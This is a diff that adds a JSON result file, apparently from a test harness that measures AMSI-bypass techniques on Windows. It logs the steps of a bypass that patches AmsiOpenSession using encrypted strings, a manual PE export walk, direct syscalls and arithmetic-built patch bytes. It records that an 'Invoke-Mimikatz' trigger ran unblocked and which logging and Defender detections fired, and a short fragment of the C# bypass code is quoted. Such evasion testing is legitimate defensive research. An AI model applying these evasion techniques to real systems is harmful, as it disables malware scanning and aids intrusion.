@@ -1,0 +1,109 @@
+﻿{
+    "functionalTest":  {
+                           "bypassEffective":  true,
+                           "amsiBlocked":  false,
+                           "triggerContent":  "Invoke-Mimikatz"
+                       },
+    "bypassResult":  {
+                         "steps":  [
+                                       {
+                                           "Detail":  "SQU mode: resolve=ManualPEWalk, protect=DirectSyscall, strings=Encrypted, patch=Arithmetic, target=AmsiOpenSession",
+                                           "Step":  "Init",
+                                           "Timestamp":  "2026-12-07T12:47:13.0562264+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Compiling inline C# with selected evasion layers",
+                                           "Step":  "CompileCSHarp",
+                                           "Timestamp":  "2026-12-07T12:47:13.0562264+04:00"
+                                       },
+                                       {
+                                           "Detail":  "XOR-encrypting sensitive strings with key 0x1A",
+                                           "Step":  "EncryptStrings",
+                                           "Timestamp":  "2026-12-07T12:47:13.6912437+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Resolving AmsiOpenSession via manual PE export table walk (no GetProcAddress)",
+                                           "Step":  "ManualPEResolve",
+                                           "Timestamp":  "2026-12-07T12:47:13.6932498+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Using NtProtectVirtualMemory direct syscall for memory protection",
+                                           "Step":  "DirectSyscall",
+                                           "Timestamp":  "2026-12-07T12:47:13.6932498+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Constructing patch bytes via arithmetic operations (no static signature)",
+                                           "Step":  "ArithmeticPatch",
+                                           "Timestamp":  "2026-12-07T12:47:13.6932498+04:00"
+                                       },
+                                       {
+                                           "Detail":  "SQU bypass applied successfully (target: AmsiOpenSession)",
+                                           "Step":  "Complete",
+                                           "Timestamp":  "2026-12-07T12:47:13.6932498+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Testing bypass effectiveness with trigger string",
+                                           "Step":  "FunctionalTest",
+                                           "Timestamp":  "2026-12-07T12:47:13.7091893+04:00"
+                                       },
+                                       {
+                                           "Detail":  "AMSI bypass effective - trigger content executed without interception",
+                                           "Step":  "FunctionalResult",
+                                           "Timestamp":  "2026-12-07T12:47:13.7117521+04:00"
+                                       }
+                                   ],
+                         "durationMs":  679,
+                         "success":  true,
+                         "executed":  true,
+                         "error":  null
+                     },
+    "detections":  {
+                       "summary":  {
+                                       "sysmonDetected":  false,
+                                       "scriptBlockDetected":  false,
+                                       "etwDetected":  true,
+                                       "totalDetections":  1,
+                                       "defenderDetected":  false
+                                   },
+                       "etwEvents":  [
+                                         {
+                                             "eventId":  4103,
+                                             "timestamp":  "2026-12-07T12:47:13.6909433+04:00",
+                                             "message":  "CommandInvocation(Add-Type): \"Add-Type\"\r\nParameterBinding(Add-Type): name=\"TypeDefinition\"; value=\"using System;\nusing System.Runtime.InteropServices;\n\npublic class SQUBypass {\n    // ---- P/Invoke declarations ----\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr LoadLibrary(string lpFileName);\n\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);\n\n    [DllImport(\"kernel32.dll\", ...",
+                                             "provider":  "Microsoft-Windows-PowerShell"
+                                         }
+                                     ],
+                       "defenderAlerts":  [
+
+                                          ],
+                       "scriptBlockLogs":  [
+                                               {
+                                                   "contentSnippet":  "\r\n#requires -version 3.0\r\n\r\ntry { Microsoft.PowerShell.Core\\Set-StrictMode -Off } catch { }\r\n\r\n$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module\r\n\r\n$script:ClassName = \u0027root\\Microsoft\\Windows\\Defender\\MSFT_MpBehavioralNetworkBlockingRules\u0027\r\n$script:ClassVersion = \u00271.0\u0027\r\n$script:ModuleVersion = \u00271.0\u0027\r\n$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]\r\n\r\n$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()\r\n\r\nMicrosoft...",
+                                                   "eventId":  4104,
+                                                   "timestamp":  "2026-12-07T12:47:12.8793701+04:00",
+                                                   "scriptBlockId":  "583ad0f4-1ac6-41eb-91a8-b5784b4899e6",
+                                                   "contentMatch":  false
+                                               }
+                                           ],
+                       "sysmonEvents":  [
+
+                                        ]
+                   },
+    "metadata":  {
+                     "isSampleData":  false,
+                     "variant":  "sultan-full",
+                     "timestamp":  "2026-12-07T12:47:12.6117039+04:00",
+                     "runLabel":  "sultan-full-OpenSession_run-02",
+                     "defenderVersion":  "1.463.646.0",
+                     "processIsolated":  true,
+                     "osVersion":  "Microsoft Windows NT 10.0.26300.0",
+                     "psVersion":  "5.1.26100.9818",
+                     "target":  "AmsiOpenSession",
+                     "mode":  "sultan",
+                     "harnessVersion":  "2.1",
+                     "hostname":  "SYN-IT-ABDULLAH",
+                     "layers":  [
+
+                                ]
+                 }
+}
